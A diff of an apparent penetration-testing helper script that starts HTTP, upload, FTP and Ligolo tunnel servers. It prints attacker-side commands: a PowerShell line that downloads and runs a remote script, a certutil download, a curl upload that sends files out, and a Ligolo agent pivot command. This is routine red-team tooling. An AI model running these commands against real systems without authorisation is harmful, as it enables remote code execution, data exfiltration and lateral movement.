@@ -108,14 +108,14 @@ httpserv(){
     fi
     chnic
     echo -e "OPENING HTTP SERVER AT http://$ip:$1\n"
-    echo -e "WINDOWS COMMANDS:\n"
+    echo -e "WINDOWS FILE TRANSFERS:\n"
     echo -e "- certutil.exe -urlcache -split -f http://$ip:$1/[INPUT] [OUTPUT]'"
-    echo -e "- powershell.exe -c iex(iwr -useb -uri http://$ip:$1/FILE.ps1) \n"
+    echo -e "- powershell.exe -c iex(iwr -useb -uri http://$ip:$1/[INPUT_PS1_FILE]) \n"
 
     python3 -m http.server $1
 }
 
-httpservUP(){
+httpservup(){
     chnic
     echo "File upload available at /upload"
     echo "curl -X POST https://$ip:443/upload -F 'files=@[FILE]' --insecure"
@@ -130,10 +130,10 @@ httpservUP(){
     cat /tmp/server.crt /tmp/server.key > /tmp/server.pem
     
     # Create and use ./https directory instead of /tmp/https
-    mkdir -p ./https && cd ./https
+    mkdir -p ./HTTPS_UPLOAD_SERVER && cd ./HTTPS_UPLOAD_SERVER
     
     # Start the upload server with the certificate from /tmp
-    uploadserver 443 --server-certificate /tmp/server.pem
+    python3 -m uploadserver 443 --server-certificate /tmp/server.pem
 }
 
 ftpserv(){
@@ -169,7 +169,8 @@ ligstart(){
 
     echo -e "\n[+] OPENING LIGOLO PROXY ON \"$ip:$port\"\n"
     echo -e "\t./agent -connect $ip:$port -ignore-cert\n"
-    sudo ligolo-proxy -selfcert -nobanner -laddr "$ip:$port"
+    mkdir -p LIGOLO_DATA && cd LIGOLO_DATA && cp -r ~/TOOLS/LIGOLO_AGENTS .
+    ligolo-proxy -selfcert -nobanner -laddr "$ip:$port"
 }
 
 ligcreate(){
